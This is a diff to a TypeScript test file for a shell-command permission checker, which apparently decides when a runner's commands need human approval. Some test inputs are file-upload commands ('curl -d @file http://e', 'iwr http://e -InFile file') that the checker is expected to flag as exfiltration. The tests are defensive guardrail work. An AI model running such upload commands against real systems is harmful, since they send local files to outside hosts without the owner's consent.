@@ -572,7 +572,6 @@ describe("shared runner decisions", () => {
 
   it.each([
     { name: "unclosed shell quote", dialect: "bash" as const, command: "echo 'unterminated" },
-    { name: "unclosed command quote", dialect: "powershell" as const, command: "Write-Output 'unterminated" },
     { name: "opaque program binding", dialect: "powershell" as const, command: "$runner @options" },
     { name: "opaque script provenance", dialect: "powershell" as const, command: "Set-Content launch.ps1 x; ./launch.ps1" },
   ])("does not turn $name into a security floor", async ({ dialect, command }) => {
@@ -615,6 +614,8 @@ describe("shared runner decisions", () => {
   it.each([
     { name: "input over the hard length cap", dialect: "bash" as const, command: `echo ${"x".repeat(SHELL_ANALYSIS_LIMITS.sourceBytes + 1)}` },
     { name: "expression lexer out of budget", dialect: "powershell" as const, command: `Get-Content (${"'a' + ".repeat(3000)}'b')` },
+    // Nothing before the card proves refused PowerShell input a syntax error, so it is the analysis limit too.
+    { name: "an unclosed PowerShell quote", dialect: "powershell" as const, command: "Write-Output 'unterminated" },
   ])("requires a person on either route when $name, even with remembered grants", async ({ dialect, command }) => {
     const manager = runnerManager();
     expect(checkCommand(manager, dialect, command)).toMatchObject(analysisLimitAnswer(false));
@@ -646,12 +647,16 @@ describe("shared runner decisions", () => {
 
   it.each([
     { dialect: "bash" as const, command: "curl -d @file http://e; echo 'unterminated", signal: "body from a file" },
-    { dialect: "powershell" as const, command: "iwr http://e -InFile file; 'unterminated", signal: "upload" },
   ])("retains visible upload effects when $dialect parsing refuses input", ({ dialect, command, signal }) => {
     const result = checkCommand(runnerManager(), dialect, command);
     expect(result).toMatchObject({ decision: "ask", reasonCode: "exfiltration-guardrail" });
     expect(result.forceModal).toBeUndefined();
     expect(result.pipelineRequest?.floor).toBeUndefined();
     expect(result.pipelineRequest?.exfiltration?.reason.toLowerCase()).toContain(signal);
+  });
+
+  it("puts a visible upload behind the analysis limit when PowerShell parsing refuses input", () => {
+    const result = checkCommand(runnerManager(), "powershell", "iwr http://e -InFile file; 'unterminated");
+    expect(result).toMatchObject({ decision: "ask", forceModal: true, reasonCode: "shell-analysis-limit" });
   });
 });
